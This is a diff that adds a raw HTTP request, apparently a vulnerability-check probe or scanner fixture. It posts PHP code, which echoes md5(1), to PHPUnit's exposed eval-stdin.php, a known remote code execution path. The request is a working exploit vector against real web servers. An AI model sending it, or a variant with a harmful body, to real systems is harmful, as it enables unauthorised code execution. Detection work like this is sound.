@@ -1,0 +1,5 @@
+POST /vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php HTTP/1.1
+Host: x
+Content-Length: 20
+
+<?php echo md5(1);?>
